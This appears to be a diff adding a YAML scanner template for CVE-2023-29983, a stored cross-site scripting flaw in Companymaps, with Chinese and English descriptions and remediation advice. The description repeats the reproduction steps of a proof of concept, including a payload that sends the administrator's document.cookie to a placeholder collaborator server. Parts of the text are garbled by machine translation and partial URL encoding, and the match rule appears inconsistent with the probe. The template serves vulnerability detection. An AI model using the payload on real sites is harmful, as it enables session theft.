@@ -1,0 +1,122 @@
+Id:
+VulnIde: 'vuln-Tss-5643'
+Name: 'CVE-2023-29983-Companymaps 跨站脚本漏洞'
+CVEId: 'CVE-2023-29983'
+PrivilegeVuln: 0
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: GET
+    Url: '/rest/update/?token=PAYLOAD'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: |-
+      alert(1)
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-79'
+CvssScore: '6.5'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】CVE-2023-29983-Companymaps 跨站脚本漏洞
+  
+  【复现要点（语料节选）】
+  %3Cp%3E#漏洞标题：存储的跨站点脚本%3C/p%3E
+  %3Cul%3E
+  %3Cli%3EGoogle Dark：%3C/li%3E
+  %3Cli%3E日期 ： 2023 年 4 月 27 日%3C/li%3E
+  %3Cli%3E漏洞作者：Lucas Noki（0x原型）%3C/li%3E
+  %3Cli%3EVendor Homepage: %3Ca href="https://github.com/vogtmh"%3Ehttps://github.com/vogtmh%3C/a%3E%3C/li%3E
+  %3Cli%3E软件链接：https://github.com/vogtmhAA/cmaps%3C/li%3E
+  %3Cli%3E版本： 8.0%3C/li%3E
+  %3Cli%3E在：Mac、Windows、Linux上测试%3C/li%3E
+  %3Cli%3ECVE： CVE—2023 — 29983%3C/li%3E
+  %3C/ul%3E
+  %3Cul%3E
+  %3Cli%3E描述：*%3C/li%3E
+  %3C/ul%3E
+  %3Cp%3E发现的漏洞是存储跨站点脚本。什么时候'休息/更新/？token='端点受到请求的攻击，其中token参数包含恶意有效负载，我们有可能sXSS。发生这种情况是因为输入没有经过消毒。它按原样写入数据库。然后，如果管理员访问收件箱日志选项卡，则请求将从数据库中取出并直接回显到页面中。每次有人访问收件箱日志或刷新它时，都会触发XSS。%3C/p%3E
+  %3Cul%3E
+  %3Cli%3E复制步骤：*%3C/li%3E
+  %3C/ul%3E
+  %3Cp%3E1.克隆存储库并安装应用程序%3Cbr%3E
+  2.通过“token”参数将恶意制作的有效负载发送到以下端点：/rest/Update/？token=%3Cbr%3E
+  3.使用的有效负载是：%3C!-- raw HTML omitted --%3Enew+Image（）.SRC=\http://YOUR_COLLABORATOR_SERVER/?c=${document.cookie}`%3C!-- raw HTML omitted --%3E%3Cbr%3E
+  4.只需访问完整的网址：http://IP/rest/update/?token=PAYLOAD就足够了。%3Cbr%3E
+  5.登录管理面板并转到：/admin/index.php下的收件箱日志？tab=收件箱日志%3Cbr%3E
+  6.检查您的合作者服务器。您应该有一个请求，其中admins cookie是c参数的值%3C/p%3E
+  %3Cp%3E在现实情况下，您需要等待管理员登录应用程序并打开“收件箱日志”选项卡。%3C/p%3E
+  %3Cp%3E特别感谢iCaotix，他极大地帮助了我设置环境并调试了我的有效负载。%3C/p%3E
+  %3C
+  
+  【判定依据】payload 原样回显于响应即判定。
+  【语料来源】xsssql（xsssql/aid-9828）
+Solution: |-
+  对所有用户可控输出按上下文转义（HTML/属性/JS 编码）；富文本走服务端白名单净化；配置 CSP。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=109828
+  https://github.com/zPrototype/CVE-2023-29983
+  https://github.com/vogtmh
+  https://github.com/vogtmh%3C/a%3E%3C/li%3E
+  https://github.com/vogtmhAA/cmaps%3C/li%3E
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: CVE-2023-29983-Companymaps 跨站脚本漏洞
+    Description: |
+      【语料描述】CVE-2023-29983-Companymaps 跨站脚本漏洞
+      
+      【复现要点（语料节选）】
+      %3Cp%3E#漏洞标题：存储的跨站点脚本%3C/p%3E
+      %3Cul%3E
+      %3Cli%3EGoogle Dark：%3C/li%3E
+      %3Cli%3E日期 ： 2023 年 4 月 27 日%3C/li%3E
+      %3Cli%3E漏洞作者：Lucas Noki（0x原型）%3C/li%3E
+      %3Cli%3EVendor Homepage: %3Ca href="https://github.com/vogtmh"%3Ehttps://github.com/vogtmh%3C/a%3E%3C/li%3E
+      %3Cli%3E软件链接：https://github.com/vogtmhAA/cmaps%3C/li%3E
+      %3Cli%3E版本： 8.0%3C/li%3E
+      %3Cli%3E在：Mac、Windows、Linux上测试%3C/li%3E
+      %3Cli%3ECVE： CVE—2023 — 29983%3C/li%3E
+      %3C/ul%3E
+      %3Cul%3E
+      %3Cli%3E描述：*%3C/li%3E
+      %3C/ul%3E
+      %3Cp%3E发现的漏洞是存储跨站点脚本。什么时候'休息/更新/？token='端点受到请求的攻击，其中token参数包含恶意有效负载，我们有可能sXSS。发生这种情况是因为输入没有经过消毒。它按原样写入数据库。然后，如果管理员访问收件箱日志选项卡，则请求将从数据库中取出并直接回显到页面中。每次有人访问收件箱日志或刷新它时，都会触发XSS。%3C/p%3E
+      %3Cul%3E
+      %3Cli%3E复制步骤：*%3C/li%3E
+      %3C/ul%3E
+      %3Cp%3E1.克隆存储库并安装应用程序%3Cbr%3E
+      2.通过“token”参数将恶意制作的有效负载发送到以下端点：/rest/Update/？token=%3Cbr%3E
+      3.使用的有效负载是：%3C!-- raw HTML omitted --%3Enew+Image（）.SRC=\http://YOUR_COLLABORATOR_SERVER/?c=${document.cookie}`%3C!-- raw HTML omitted --%3E%3Cbr%3E
+      4.只需访问完整的网址：http://IP/rest/update/?token=PAYLOAD就足够了。%3Cbr%3E
+      5.登录管理面板并转到：/admin/index.php下的收件箱日志？tab=收件箱日志%3Cbr%3E
+      6.检查您的合作者服务器。您应该有一个请求，其中admins cookie是c参数的值%3C/p%3E
+      %3Cp%3E在现实情况下，您需要等待管理员登录应用程序并打开“收件箱日志”选项卡。%3C/p%3E
+      %3Cp%3E特别感谢iCaotix，他极大地帮助了我设置环境并调试了我的有效负载。%3C/p%3E
+      %3C
+      
+      【判定依据】payload 原样回显于响应即判定。
+      【语料来源】xsssql（xsssql/aid-9828）
+    Solution: |
+      对所有用户可控输出按上下文转义（HTML/属性/JS 编码）；富文本走服务端白名单净化；配置 CSP。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Cross-Site Scripting (xsssql aid-9828)
+    Description: |
+      [Corpus] Cross-Site Scripting in the component described by the article (aid-9828). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Escape all user-controlled output by context (HTML/attribute/JS encoding); sanitize rich text with server-side allowlists; configure CSP.
+    AffectedProducts: ""
